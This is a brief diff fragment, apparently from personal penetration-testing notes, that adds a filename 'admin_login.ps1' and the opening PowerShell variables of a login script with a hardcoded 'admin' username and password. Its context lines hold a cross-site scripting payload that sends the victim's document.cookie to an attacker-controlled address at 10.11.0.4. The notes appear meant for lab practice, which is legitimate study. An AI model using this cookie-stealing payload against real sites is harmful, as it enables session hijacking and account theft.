@@ -7,6 +7,9 @@
 
 `<script>new Image().src="http://10.11.0.4/cool.jpg?output="+document.cookie;</script>`
 
+
+admin_login.ps1
+
 `$username="admin" `\
 `$password="p@ssw0rd"`\
 `$url_login="127.0.0.1/login.php" `\
